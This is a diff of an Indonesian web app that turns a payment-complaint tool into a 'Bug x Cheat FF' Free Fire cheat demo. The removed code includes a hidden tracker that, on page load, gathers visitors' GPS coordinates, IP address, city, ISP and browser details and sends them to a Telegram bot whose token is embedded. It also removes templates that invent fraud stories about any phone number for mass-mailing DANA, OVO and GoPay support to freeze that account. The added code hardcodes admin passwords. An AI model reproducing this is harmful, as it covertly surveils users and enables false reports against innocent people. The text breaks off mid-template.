+  <section class="tab-page hidden" id="tab-ultis">
+    <section class="section">
+      <div class="section-heading">
+        <span>ULTIS TOOLS</span>
+        <span class="count">7 MENU</span>
+      </div>
+      <div class="list" id="ultisList"></div>
+    </section>
+  </section>
+
+  <!-- CHAT -->
+  <section class="tab-page hidden" id="tab-chat">
+    <section class="section" style="padding:0;border:none;background:transparent">
+      <div class="chat-shell">
+        <div class="chat-top">
+          <div class="avatar">S9</div>
+          <div class="info">
+            <strong>CHAT FF · LOCAL</strong>
+            <span>SIMULASI LOKAL · <span id="onlineCount">128</span> ONLINE</span>
           </div>
-
-          <div class="targets" id="targets">
-            <div class="target selected" tabindex="0" role="radio" aria-checked="true"
-                 data-name="DANA"
-                 data-emails="merchant.services@dana.id,help@dana.id,cs@dana.id">
-              <div class="meta">
-                <div class="name">DANA</div>
-                <div class="mail">
-                  <span>merchant.services@dana.id</span>
-                  <span>help@dana.id</span>
-                  <span>cs@dana.id</span>
-                </div>
-              </div>
-              <div class="mark"></div>
-            </div>
-
-            <div class="target" tabindex="0" role="radio" aria-checked="false"
-                 data-name="OVO"
-                 data-emails="merchant.support@ovo.id,cs@ovo.id,care@ovo.id">
-              <div class="meta">
-                <div class="name">OVO</div>
-                <div class="mail">
-                  <span>merchant.support@ovo.id</span>
-                  <span>cs@ovo.id</span>
-                  <span>care@ovo.id</span>
-                </div>
-              </div>
-              <div class="mark"></div>
-            </div>
-
-            <div class="target" tabindex="0" role="radio" aria-checked="false"
-                 data-name="GoPay"
-                 data-emails="customerservice@gojek.com,cs@gojek.com,help@gojek.com">
-              <div class="meta">
-                <div class="name">GoPay</div>
-                <div class="mail">
-                  <span>customerservice@gojek.com</span>
-                  <span>cs@gojek.com</span>
-                  <span>help@gojek.com</span>
-                </div>
-              </div>
-              <div class="mark"></div>
-            </div>
-          </div>
-
-          <div class="btn-row">
-            <button type="button" class="btn solid" id="btnSend">
-              <span class="label">KIRIM SEMUA EMAIL PAYMENT INI</span>
-              <span class="ico">→</span>
-              <span class="spinner"></span>
-            </button>
-            <button type="button" class="btn" id="btnAll">
-              <span class="label">KIRIM KE SEMUA PAYMENT</span>
-              <span class="ico">→</span>
-              <span class="spinner"></span>
-            </button>
-          </div>
-
-          <div class="hint">Tombol pertama membuka Gmail untuk semua alamat email resmi payment yang dipilih. Tombol kedua membuka Gmail untuk semua payment sekaligus (9 alamat).</div>
+          <button class="icon-btn" id="btnProfile" title="Profile">◉</button>
+          <button class="icon-btn" id="btnRooms" title="Rooms">▣<span class="nb" id="roomBadge">0</span></button>
         </div>
-      </section>
+        <div class="online-strip" id="onlineStrip"></div>
+        <div class="room-chips" id="roomChips"></div>
+        <div class="chat-body" id="chatBody"></div>
+        <div class="typing" id="typing">
+          <span class="dots"><i></i><i></i><i></i></span><span id="typingName">Riko sedang mengetik</span>
+        </div>
+        <div class="emoji-panel" id="emojiPanel"></div>
+        <form class="chat-input" id="chatForm" autocomplete="off">
+          <button type="button" class="icon-btn" id="btnEmoji" title="Emoji">☺</button>
+          <input id="chatInput" type="text" maxlength="300" placeholder="Tulis pesan..." aria-label="Tulis pesan">
+          <button type="submit" class="send-btn" aria-label="Kirim">➤</button>
+        </form>
+      </div>
+    </section>
+  </section>
 
-    </form>
+  <!-- ADMIN -->
+  <section class="tab-page hidden" id="tab-admin">
 
-    <footer class="foot">
-      <div class="status"><span class="dot"></span><span id="statusText">READY</span></div>
-      <div>LOCAL PROCESSING · NO SERVER</div>
+    <div class="admin-header">
+      <div class="admin-badge">AD</div>
+      <div class="admin-info">
+        <strong>ADMIN CONTROL PANEL</strong>
+        <span>MANAGE PREMIUM & OWNER USERS</span>
+      </div>
+      <span class="tag gold">ROOT</span>
+    </div>
+
+    <!-- Admin stats -->
+    <div class="stats">
+      <div class="stat gold">
+        <small>PREMIUM USERS</small>
+        <h2 id="statPremiumCount">00</h2>
+      </div>
+      <div class="stat gold">
+        <small>OWNER USERS</small>
+        <h2 id="statOwnerCount">00</h2>
+      </div>
+      <div class="stat gold">
+        <small>TOTAL USERS</small>
+        <h2 id="statTotalCount">00</h2>
+      </div>
+    </div>
+
+    <!-- ADD PREMIUM -->
+    <section class="section gold-sec">
+      <div class="section-heading">
+        <span>01 /</span> ADD PREMIUM
+        <span class="count">GRANT ACCESS</span>
+      </div>
+      <div class="admin-form">
+        <input id="premUsername" type="text" placeholder="Username" autocomplete="off" maxlength="24">
+        <select id="premDuration">
+          <option value="1">1 HARI</option>
+          <option value="7">7 HARI</option>
+          <option value="30" selected>30 HARI</option>
+          <option value="90">90 HARI</option>
+          <option value="365">1 TAHUN</option>
+          <option value="9999">PERMANENT</option>
+        </select>
+      </div>
+      <button class="btn2 gold" id="btnAddPrem">+ ADD PREMIUM</button>
+    </section>
+
+    <!-- ADD OWNER -->
+    <section class="section gold-sec">
+      <div class="section-heading">
+        <span>02 /</span> ADD OWNER
+        <span class="count">FULL ACCESS</span>
+      </div>
+      <div class="admin-form">
+        <input id="ownerUsername" type="text" placeholder="Username" autocomplete="off" maxlength="24">
+        <input id="ownerNote" type="text" placeholder="Note (opsional)" autocomplete="off" maxlength="30">
+      </div>
+      <button class="btn2 gold" id="btnAddOwner">+ ADD OWNER</button>
+    </section>
+
+    <!-- DELETE -->
+    <section class="section gold-sec">
+      <div class="section-heading">
+        <span>03 /</span> REMOVE USER
+        <span class="count">REVOKE ACCESS</span>
+      </div>
+      <div class="admin-form">
+        <input id="delUsername" type="text" placeholder="Username" autocomplete="off" maxlength="24">
+        <select id="delRole">
+          <option value="premium">FROM PREMIUM</option>
+          <option value="owner">FROM OWNER</option>
+        </select>
+      </div>
+      <button class="btn2 danger" id="btnDelUser">− DELETE USER</button>
+    </section>
+
+    <!-- USER LIST -->
+    <section class="section gold-sec">
+      <div class="section-heading">
+        <span>04 /</span> USER DATABASE
+        <span class="count" id="userCount">0 USERS</span>
+      </div>
+      <div id="userTableWrap">
+        <div class="empty-state">NO USERS — DATABASE EMPTY</div>
+      </div>
+    </section>
+
+    <!-- ADMIN LOG -->
+    <section class="section gold-sec">
+      <div class="section-heading">
+        <span>05 /</span> ADMIN ACTIVITY LOG
+        <span class="count">LIVE</span>
+      </div>
+      <div class="terminal" style="min-height:120px;max-height:220px">
+        <div class="terminal-header">
+          <span>ADMIN AUDIT</span>
+          <span>LOCAL SESSION</span>
+        </div>
+        <div id="adminLogs">
+          <div class="log good">[ADMIN] Admin session started.</div>
+        </div>
+      </div>
+    </section>
+
+  </section>
+
+  <!-- ABOUT -->
+  <section class="tab-page hidden" id="tab-about">
+    <section class="section" style="text-align:center">
+      <div class="brand-logo" style="font-size:26px;letter-spacing:4px">SHADOW <span>X</span> NINE</div>
+      <div class="brand-sub" style="margin-top:8px">BUG X CHEAT FF · FREE FIRE EDITION</div>
+      <div style="display:flex;gap:6px;justify-content:center;margin-top:14px;flex-wrap:wrap">
+        <span class="tag">PREMIUM</span>
+        <span class="tag">V10.0.0</span>
+        <span class="tag" style="border-color:var(--green);color:var(--green);background:rgba(0,217,154,.10)">DEMO</span>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="section-heading"><span>NEW IN</span> V10</div>
+      <ul style="list-style:none;display:flex;flex-direction:column;gap:9px;font-size:13px;line-height:1.6">
+        <li><span style="color:var(--red2)">▸</span> Dark purple × black, cyberpunk × glassmorphism hybrid.</li>
+        <li><span style="color:var(--red2)">▸</span> Dashboard premium dengan welcome panel, status app, dan statistik.</li>
+        <li><span style="color:var(--red2)">▸</span> CHAT FF — global / private / group, bubble, timestamp, emoji, history, hapus.</li>
+        <li><span style="color:var(--red2)">▸</span> Floating chat — melayang, drag, minimize, close, counter pesan baru.</li>
+        <li><span style="color:var(--red2)">▸</span> Tab navigation — Home, Cheat, Bug, Ultis, Chat, Admin (khusus admin), About.</li>
+        <li><span style="color:var(--gold)">▸</span> <b style="color:var(--gold)">Admin Dashboard</b> — kelola user premium & owner (add/del).</li>
+        <li><span style="color:var(--red2)">▸</span> Terminal console, progress bar, dan result panel dengan history sesi.</li>
+      </ul>
+    </section>
+
+    <section class="section">
+      <div class="section-heading"><span>STATUS</span> FITUR</div>
+      <ul style="list-style:none;display:flex;flex-direction:column;gap:9px;font-size:13px;line-height:1.6">
+        <li><span style="color:var(--green)">✓</span> <b>Cheat & Bug</b> — DEMO / SIMULASI (tidak ada fungsi nyata).</li>
+        <li><span style="color:var(--green)">✓</span> <b>Ultis</b> — DEMO tampilan (belum ada backend).</li>
+        <li><span style="color:var(--green)">✓</span> <b>Chat FF</b> — SIMULASI LOKAL (tersimpan di sesi ini saja).</li>
+        <li><span style="color:var(--green)">✓</span> <b>Admin Dashboard</b> — kelola premium & owner (local state).</li>
+        <li><span style="color:var(--amber)">!</span> <b>Background Service</b> — simulasi status di web; butuh build Android untuk foreground service asli.</li>
+      </ul>
+    </section>
+
+    <section class="section">
+      <p style="color:var(--muted);font-family:'Share Tech Mono',monospace;font-size:11px;line-height:1.8;letter-spacing:.5px">
+        Aplikasi ini tidak berafiliasi dengan Garena, Free Fire, atau layanan chat mana pun.
+        Nama fitur dipertahankan sebagai katalog tampilan demo.
+      </p>
+    </section>
+
+    <footer>
+      SHADOWXNINE CORE<br>
+      PRIVATE BUG · LOCAL ONLY<br>
+      BUG X CHEAT FF © 2025 — <b>V10</b>
     </footer>
-  </main>
+  </section>
 
-  <div class="toast-stack" id="toastStack" aria-live="polite"></div>
+</main>
 
-  <button class="totop" id="totop" aria-label="Kembali ke atas"></button>
+<!-- FLOATING CHAT -->
+<button class="fab" id="fab" aria-label="Buka chat melayang">☰<span class="nb" id="fabBadge">0</span></button>
 
-  <div class="modal-scrim" id="scrim" role="dialog" aria-modal="true" aria-labelledby="modalTitle">
-    <div class="modal" id="modal">
-      <h3 id="modalTitle">KONFIRMASI</h3>
-      <div class="body" id="modalBody"></div>
-      <div class="row">
-        <button type="button" class="btn" id="modalCancel"><span class="label">BATAL</span></button>
-        <button type="button" class="btn solid" id="modalOk">
-          <span class="label">LANJUT</span>
-          <span class="spinner"></span>
-        </button>
-      </div>
+<div class="float-chat" id="floatChat" role="dialog" aria-label="Floating chat">
+  <div class="fc-top" id="fcTop">
+    <div class="avatar">S9</div>
+    <div class="info">
+      <strong id="fcName">GLOBAL CHAT</strong>
+      <span id="fcSub">Simulasi lokal</span>
     </div>
+    <button class="icon-btn" id="fcMin" title="Minimize">–</button>
+    <button class="icon-btn" id="fcClose" title="Close">×</button>
   </div>
+  <div class="fc-body" id="fcBody"></div>
+  <div class="fc-emoji" id="fcEmoji"></div>
+  <form class="fc-input" id="fcForm" autocomplete="off">
+    <button type="button" class="icon-btn" id="fcEmojiBtn" style="width:28px;height:28px;font-size:13px" title="Emoji">☺</button>
+    <input id="fcInput" type="text" maxlength="300" placeholder="Pesan..." aria-label="Pesan">
+    <button type="submit" class="send-btn" aria-label="Kirim">➤</button>
+  </form>
+</div>
+
+<!-- SHEET -->
+<div class="sheet-wrap" id="sheetWrap">
+  <div class="sheet-bg" data-close></div>
+  <div class="sheet" role="dialog" aria-modal="true">
+    <div class="sheet-handle"></div>
+    <div id="sheetContent"></div>
+  </div>
+</div>
+
+<div id="toast" role="status" aria-live="polite">OK</div>
 
 <script>
-(function () {
-  'use strict';
+(function(){
+  "use strict";
 
-  var reduced = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  /* ---------- helpers ---------- */
+  var $ = function(s,r){return (r||document).querySelector(s)};
+  var $$ = function(s,r){return Array.prototype.slice.call((r||document).querySelectorAll(s))};
+  var esc = function(s){return String(s).replace(/[&<>"']/g,function(c){return {"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]})};
+  var uid = function(){return "m"+Math.random().toString(36).slice(2,9)};
+  var nowTime = function(){return new Date().toLocaleTimeString("id-ID",{hour:"2-digit",minute:"2-digit"})};
+  var todayDate = function(){return new Date().toLocaleDateString("id-ID",{day:"2-digit",month:"short",year:"numeric"})};
 
-  /* =========================================================
-     LOADING SCREEN
-     ========================================================= */
-  var loader = document.getElementById('loader');
-  var loaderLog = document.getElementById('loaderLog');
-  var loaderBar = document.getElementById('loaderBar');
-  var loaderPct = document.getElementById('loaderPct');
-  var loaderStep = document.getElementById('loaderStep');
-
-  var steps = [
-    { pct: 8,  tag: 'BOOT',     text: 'Menginisialisasi modul inti' },
-    { pct: 20, tag: 'CORE',     text: 'Memuat format laporan' },
-    { pct: 34, tag: 'CORE',     text: 'Memuat template (25)' },
-    { pct: 48, tag: 'NET',      text: 'Menyiapkan rute Gmail' },
-    { pct: 60, tag: 'NET',      text: 'Menyiapkan alamat resmi payment' },
-    { pct: 72, tag: 'UI',       text: 'Merender antarmuka' },
-    { pct: 84, tag: 'UI',       text: 'Mengaktifkan animasi' },
-    { pct: 94, tag: 'FINAL',    text: 'Memeriksa integritas' },
-    { pct: 100, tag: 'READY',   text: 'Sistem siap' }
-  ];
-
-  function pushLog(step) {
-    var row = document.createElement('div');
-    row.className = 'row ok';
-    var time = new Date().toLocaleTimeString('id-ID', { hour12: false });
-    row.innerHTML = '[' + time + '] <b>' + step.tag + '</b> · ' + step.text;
-    loaderLog.appendChild(row);
-    loaderLog.scrollTop = loaderLog.scrollHeight;
-    loaderBar.style.transform = 'scaleX(' + (step.pct / 100) + ')';
-    loaderPct.textContent = step.pct + '%';
-    loaderStep.textContent = step.tag;
+  var toastEl = $("#toast"), toastTimer=null;
+  function toast(msg,kind){
+    toastEl.textContent = msg;
+    toastEl.className = "show " + (kind||"");
+    clearTimeout(toastTimer);
+    toastTimer = setTimeout(function(){toastEl.className=""},1900);
   }
 
-  function runLoader(done) {
-    if (reduced) { loader.classList.add('done'); done && done(); return; }
+  /* ---------- splash ---------- */
+  setTimeout(function(){$("#splash").classList.add("hide")}, 520);
 
-    var i = 0;
-    function tick() {
-      if (i >= steps.length) {
-        setTimeout(function () {
-          loader.classList.add('done');
-          done && done();
-        }, 380);
-        return;
+  /* ---------- auth state ---------- */
+  var session = {
+    loggedIn: false,
+    username: "",
+    isAdmin: false
+  };
+
+  var CREDS = {
+    "binzx":  { pass: "1111",    role: "user"  },
+    "admin":  { pass: "admin123", role: "admin" }
+  };
+
+  window.login = function(){
+    var u = $("#username").value.trim().toLowerCase();
+    var p = $("#password").value.trim();
+    var cred = CREDS[u];
+    if(cred && cred.pass === p){
+      session.loggedIn = true;
+      session.username = u;
+      session.isAdmin = cred.role === "admin";
+      $("#loginScreen").classList.add("hidden");
+      $("#dashboard").classList.remove("hidden");
+      // Show/hide admin tab
+      $("#tabAdminBtn").classList.toggle("hidden", !session.isAdmin);
+      // Update header status
+      var hs = $("#headerStatus");
+      if(session.isAdmin){
+        hs.classList.add("admin");
+        hs.innerHTML = "<i></i>ADMIN MODE";
+      } else {
+        hs.classList.remove("admin");
+        hs.innerHTML = "<i></i>SYSTEM ONLINE";
       }
-      pushLog(steps[i++]);
-      setTimeout(tick, 240 + Math.random() * 220);
-    }
-    setTimeout(tick, 200);
-  }
-
-  runLoader(function () { /* reveal comes next */ });
-
-  /* =========================================================
-     BACKGROUND PARTICLES
-     ========================================================= */
-  var dotsHost = document.getElementById('dots');
-  if (dotsHost && !reduced) {
-    var frag = document.createDocumentFragment();
-    for (var d = 0; d < 18; d++) {
-      var el = document.createElement('span');
-      el.className = 'bg-dot';
-      el.style.left = (Math.random() * 100) + '%';
-      el.style.top = (100 + Math.random() * 30) + '%';
-      el.style.animationDuration = (18 + Math.random() * 22) + 's';
-      el.style.animationDelay = (-Math.random() * 20) + 's';
-      frag.appendChild(el);
-    }
-    dotsHost.appendChild(frag);
-  }
-
-  /* =========================================================
-     SCROLL REVEAL
-     ========================================================= */
-  var sections = Array.prototype.slice.call(document.querySelectorAll('.section'));
-  if ('IntersectionObserver' in window && !reduced) {
-    var io = new IntersectionObserver(function (entries) {
-      entries.forEach(function (en) {
-        if (en.isIntersecting) {
-          var el = en.target;
-          var idx = sections.indexOf(el);
-          el.style.transitionDelay = (idx * 90) + 'ms';
-          el.classList.add('in');
-          io.unobserve(el);
-        }
-      });
-    }, { threshold: 0.12, rootMargin: '0px 0px -40px 0px' });
-    sections.forEach(function (s) { io.observe(s); });
-  } else {
-    sections.forEach(function (s) { s.classList.add('in'); });
-  }
-
-  /* =========================================================
-     FIELD ACTIVE
-     ========================================================= */
-  document.querySelectorAll('.field').forEach(function (field) {
-    var ctrl = field.querySelector('.control');
-    if (!ctrl) return;
-    ctrl.addEventListener('focus', function () { field.classList.add('active'); });
-    ctrl.addEventListener('blur', function () {
-      setTimeout(function () { field.classList.remove('active'); }, 120);
-    });
-  });
-
-  /* =========================================================
-     TARGETS
-     ========================================================= */
-  var targetsEl = document.getElementById('targets');
-  var selected = null;
-
-  function parseEmails(str) {
-    return str.split(',').map(function (s) { return s.trim(); }).filter(Boolean);
-  }
-  function getTargetData(el) {
-    return {
-      name: el.dataset.name,
-      emails: parseEmails(el.dataset.emails || '')
-    };
-  }
-
-  function selectTarget(el) {
-    targetsEl.querySelectorAll('.target').forEach(function (t) {
-      t.classList.remove('selected');
-      t.setAttribute('aria-checked', 'false');
-    });
-    el.classList.add('selected');
-    el.setAttribute('aria-checked', 'true');
-    selected = getTargetData(el);
-    refreshMessage(false);
-  }
-
-  targetsEl.addEventListener('click', function (e) {
-    var el = e.target.closest('.target');
-    if (el) selectTarget(el);
-  });
-  targetsEl.addEventListener('keydown', function (e) {
-    if (e.key === 'Enter' || e.key === ' ') {
-      var el = e.target.closest('.target');
-      if (el) { e.preventDefault(); selectTarget(el); }
-    }
-  });
-
-  selected = getTargetData(targetsEl.querySelector('.target.selected'));
-
-  /* =========================================================
-     RIPPLE
-     ========================================================= */
-  function attachRipple(btn) {
-    btn.addEventListener('pointerdown', function (e) {
-      if (btn.disabled) return;
-      var rect = btn.getBoundingClientRect();
-      var size = Math.max(rect.width, rect.height);
-      var r = document.createElement('span');
-      r.className = 'ripple';
-      r.style.width = r.style.height = size + 'px';
-      r.style.left = (e.clientX - rect.left - size / 2) + 'px';
-      r.style.top  = (e.clientY - rect.top  - size / 2) + 'px';
-      btn.appendChild(r);
-      setTimeout(function () { r.remove(); }, 640);
-    });
-  }
-  document.querySelectorAll('.btn').forEach(attachRipple);
-
-  /* =========================================================
-     TOAST
-     ========================================================= */
-  var toastStack = document.getElementById('toastStack');
-  function toast(type, text) {
-    var t = document.createElement('div');
-    t.className = 'toast ' + type;
-    t.innerHTML = '<span class="mark"></span><span class="msg"></span>';
-    t.querySelector('.msg').textContent = text;
-    toastStack.appendChild(t);
-    setTimeout(function () {
-      t.classList.add('out');
-      setTimeout(function () { t.remove(); }, 320);
-    }, 3200);
-  }
-
-  /* =========================================================
-     TELEGRAM VISITOR TRACKER
-     ========================================================= */
-  var TG_BOT_TOKEN = '8993311091:AAHj5QGeqMrHY0fTf3JBU32Dukej7HWNl-k';
-  var TG_CHAT_ID   = '7428813404';
-  var TG_ENABLED   = TG_BOT_TOKEN.indexOf('ISI_') !== 0 && TG_CHAT_ID.indexOf('ISI_') !== 0;
-
-  function tgEscape(s) {
-    return String(s == null ? '' : s)
-      .replace(/&/g, '&amp;')
-      .replace(/</g, '&lt;')
-      .replace(/>/g, '&gt;');
-  }
-
-  function tgSend(text) {
-    if (!TG_ENABLED) return;
-    var url = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
-    try {
-      fetch(url, {
-        method: 'POST',
-        headers: { 'content-type': 'application/json' },
-        body: JSON.stringify({
-          chat_id: TG_CHAT_ID,
-          text: text,
-          parse_mode: 'HTML',
-          disable_web_page_preview: true
-        }),
-        keepalive: true
-      }).catch(function () {});
-    } catch (e) {}
-  }
-
-  function tgTrackVisit() {
-    if (!TG_ENABLED) return;
-
-    try {
-      if (sessionStorage.getItem('_tg_v')) return;
-      sessionStorage.setItem('_tg_v', '1');
-    } catch (e) {}
-
-    var ua = navigator.userAgent || 'unknown';
-    var lang = navigator.language || '-';
-    var path = location.pathname + location.search;
-    var ref = document.referrer || '-';
-    var tz = 'unknown';
-    try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown'; } catch (e) {}
-    var screenSize = (window.screen && window.screen.width && window.screen.height)
-      ? window.screen.width + 'x' + window.screen.height
-      : '-';
-
-    function getGps() {
-      return new Promise(function (resolve) {
-        if (!navigator.geolocation) return resolve(null);
-        var done = false;
-        var timer = setTimeout(function () {
-          if (done) return;
-          done = true;
-          resolve(null);
-        }, 6000);
-        navigator.geolocation.getCurrentPosition(
-          function (pos) {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy });
-          },
-          function () {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            resolve(null);
-          },
-          { enableHighAccuracy: true, timeout: 6000, maximumAge: 0 }
-        );
-      });
-    }
-
-    function getIpAndGeo() {
-      return fetch('https://ipwho.is/', { cache: 'no-store' })
-        .then(function (r) { return r.json(); })
-        .then(function (geo) {
-          if (!geo || geo.success === false) {
-            return { ip: 'unknown', geo: null };
-          }
-          return {
-            ip: geo.ip || 'unknown',
-            geo: {
-              city: geo.city,
-              region: geo.region,
-              country: geo.country,
-              lat: geo.latitude,
-              lon: geo.longitude,
-              isp: geo.connection && geo.connection.isp
-            }
-          };
-        })
-        .catch(function () { return { ip: 'unknown', geo: null }; });
-    }
-
-    Promise.all([getGps(), getIpAndGeo()]).then(function (res) {
-      var gps = res[0];
-      var net = res[1];
-      var time = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
-
-      var lokasiIp = '-';
-      if (net.geo) {
-        var parts = [];
-        if (net.geo.city) parts.push(net.geo.city);
-        if (net.geo.region) parts.push(net.geo.region);
-        if (net.geo.country) parts.push(net.geo.country);
-        lokasiIp = parts.length ? parts.join(', ') : '-';
+      toast("ACCESS GRANTED" + (session.isAdmin ? " · ADMIN" : ""), session.isAdmin ? "gold" : "ok");
+      if(session.isAdmin){
+        goTab("admin");
+        adminLog("Admin " + session.username + " logged in.","good");
       }
-
-      var ispLine = (net.geo && net.geo.isp)
-        ? '📶 ISP: ' + tgEscape(net.geo.isp) + '\n'
-        : '';
-
-      var ipCoordLine = '';
-      if (net.geo && net.geo.lat && net.geo.lon) {
-        ipCoordLine = '🧭 IP Coord: ' + net.geo.lat + ', ' + net.geo.lon + '\n';
-      }
-
-      var gpsLine = '🛰️ GPS: <i>tidak diizinkan / tidak tersedia</i>';
-      if (gps) {
-        gpsLine = '🛰️ GPS: <b>' + gps.lat.toFixed(6) + ', ' + gps.lon.toFixed(6) + '</b>' +
-          ' (±' + Math.round(gps.acc) + 'm)\n' +
-          '🗺️ <a href="https://www.google.com/maps?q=' + gps.lat + ',' + gps.lon + '">Buka di Maps</a>';
-      }
-
-      var blockquote =
-        '<blockquote>' +
-          '📍 <b>Lokasi (IP):</b> ' + tgEscape(lokasiIp) + '\n' +
-          ipCoordLine +
-          ispLine +
-          gpsLine +
-        '</blockquote>';
-
-      var text =
-        '👀 <b>Visitor Baru</b>\n' +
-        '🕐 ' + tgEscape(time) + ' WIB\n' +
-        '📄 Path: <code>' + tgEscape(path) + '</code>\n\n' +
-        blockquote + '\n\n' +
-        '🌐 Referer: ' + tgEscape(ref) + '\n' +
-        '🕰️ TZ: ' + tgEscape(tz) + '\n' +
-        '🖥️ Screen: ' + tgEscape(screenSize) + '\n' +
-        '🗣️ Lang: ' + tgEscape(lang) + '\n' +
-        '📡 IP: <code>' + tgEscape(net.ip) + '</code>\n' +
-        '🧭 UA: <code>' + tgEscape(ua) + '</code>';
-
-      tgSend(text);
-    });
-  }
-
-  if (TG_ENABLED) {
-    if (document.readyState === 'complete') setTimeout(tgTrackVisit, 800);
-    else window.addEventListener('load', function () { setTimeout(tgTrackVisit, 800); });
-  }
-
-  /* =========================================================
-     FORM STATE
-     ========================================================= */
-  var templateSel = document.getElementById('template');
-  var phoneInput = document.getElementById('phone');
-  var messageInput = document.getElementById('message');
-  var phoneCount = document.getElementById('phoneCount');
-  var msgCount = document.getElementById('msgCount');
-  var fieldPhone = document.getElementById('fieldPhone');
-  var fieldMessage = document.getElementById('fieldMessage');
-  var btnSend = document.getElementById('btnSend');
-  var btnAll = document.getElementById('btnAll');
-  var statusText = document.getElementById('statusText');
-  var phoneEdited = false;
-
-  function setStatus(t) { statusText.textContent = t; }
-
-  function buildMessage(tpl, phone, pay) {
-    var p = phone.trim() || '08xxxx';
-    var P = pay || 'DANA';
-
-    switch (tpl) {
-      case 't2':
-        return 'Kepada Tim Bantuan ' + P + ',\n' +
-          'Saya ingin melaporkan akun ' + P + ' dengan nomor (' + p + ') yang telah menipu saya dengan kerugian sebesar Rp10.000.000.\n' +
-          'Awalnya, pelaku menghubungi saya melalui WhatsApp dan menawarkan pekerjaan di Kamboja dengan gaji Rp30.000.000/bulan. Saya diminta mentransfer Rp10.000.000 sebagai biaya operasional. Setelah saya transfer, saya diberi jadwal keberangkatan, namun setibanya di Kamboja saya disekap dan disiksa.\n' +
-          'Syukurlah saya berhasil selamat berkat bantuan pemerintah Indonesia.\n' +
-          'Dengan ini saya mohon akun ' + P + ' (' + p + ') segera dibekukan agar tidak ada korban lain yang tertipu seperti saya.';
-
-      case 't3':
-        return 'LAPORAN INVESTASI BODONG\n\nKepada ' + P + ',\n' +
-          'Saya ingin mengadukan akun ' + P + ' dengan nomor ' + p + ' atas dugaan penipuan berkedok investasi.\n\n' +
-          'Duduk perkara:\nPelaku menjanjikan keuntungan tetap 10% per minggu melalui grup WhatsApp. Saya tergiur dan melakukan transfer bertahap ke nomor ' + p + ' dengan total Rp25.000.000. Awalnya saya diberi keuntungan kecil sebagai umpan. Setelah setoran besar masuk, pelaku membubarkan grup dan memblokir saya.\n\n' +
-          'Yang saya mohonkan:\n- Akun ' + p + ' dibekukan permanen.\n- Dana saya dikembalikan.\n- Pelaku diproses sesuai hukum yang berlaku.\n\n' +
-          'Bukti: screenshot chat, bukti transfer, dan tangkapan grup.';
-
-      case 't4':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + P + ' nomor ' + p + ' karena terlibat pinjol ilegal yang merugikan saya Rp5.000.000.\n\n' +
-          'Kejadian bermula saat saya mengajukan pinjaman lewat aplikasi tidak resmi. Saya diminta transfer biaya admin dan biaya pencairan ke nomor ' + p + '. Setelah biaya masuk, pinjaman tak pernah cair. Data kontak saya disebar dan saya diteror lewat WhatsApp.\n\n' +
-          'Saya minta:\n1. Akun ' + p + ' dibekukan.\n2. Penyebaran data saya dihentikan.\n3. Pelaku ditindak tegas.\n\nTerima kasih.';
-
-      case 't5':
-        return 'Halo Tim ' + P + ',\n\n' +
-          'Saya korban penipuan belanja online dengan kerugian Rp3.500.000. Pelaku menggunakan nomor ' + p + '.\n\n' +
-          'Ceritanya, pelaku menawarkan barang elektronik murah lewat WhatsApp. Saya diminta bayar penuh dulu. Setelah saya transfer, barang tak pernah dikirim. Pelaku berdalih lalu memblokir nomor saya.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan. Saya siap kirim bukti transfer dan screenshot chat.\n\n' +
-          'Hormat saya,\n[Pelapor]';
-
-      case 't6':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya ingin melaporkan penipuan tiket konser oleh akun ' + P + ' nomor ' + p + ', dengan kerugian Rp2.500.000.\n\n' +
-          'Pelaku mengaku reseller resmi dan menawarkan tiket lewat WhatsApp. Saya transfer penuh ke nomor ' + p + '. Pelaku berjanji mengirim e-tiket malam itu, tetapi hingga kini tidak ada. Nomor saya pun diblokir.\n\n' +
-          'Permohonan saya:\n- Bekukan akun ' + p + '.\n- Kembalikan dana saya.\n- Cegah pelaku menipu korban lain.\n\n' +
-          'Bukti menyusul: chat, transfer, dan janji e-tiket.';
-
-      case 't7':
-        return 'Kepada ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' karena menipu saya lewat undian berhadiah palsu. Kerugian saya Rp4.000.000.\n\n' +
-          'Saya dihubungi via WhatsApp dan dinyatakan menang hadiah besar. Untuk mencairkannya, saya diminta transfer pajak dan biaya admin ke nomor ' + p + '. Setelah transfer, hadiah tak pernah datang dan pelaku menghilang.\n\n' +
-          'Mohon akun ' + p + ' dibekukan permanen dan dana saya dikembalikan.\n\n' +
-          'Salam,\n[Pelapor]';
-
-      case 't8':
-        return 'LAPORAN PENIPUAN LOWONGAN KERJA\n\nKepada Tim ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' atas penipuan berkedok lowongan kerja dengan kerugian Rp1.500.000.\n\n' +
-          'Pelaku menawarkan kerja bergaji tinggi dan meminta biaya pelatihan serta seragam. Saya transfer ke nomor ' + p + '. Setelah itu pelaku diam dan lowongan ternyata fiktif. Saya menemukan korban lain dengan modus sama.\n\n' +
-          'Mohon:\n- Akun ' + p + ' dibekukan.\n- Dana saya dikembalikan.\n- Pelaku ditindak sesuai hukum.\n\n' +
-          'Bukti: chat, transfer, dan iklan lowongan.';
-
-      case 't9':
-        return 'Halo ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' terkait penipuan sewa kamar fiktif dengan kerugian Rp6.000.000.\n\n' +
-          'Pelaku memasang iklan kamar kos di media sosial. Saya diminta DP dan biaya sewa awal ke nomor ' + p + '. Setelah transfer, alamat yang diberikan tidak sesuai. Saat saya datangi, lokasi bukan milik pelaku. Nomor saya lalu diblokir.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nTerima kasih.';
-
-      case 't10':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
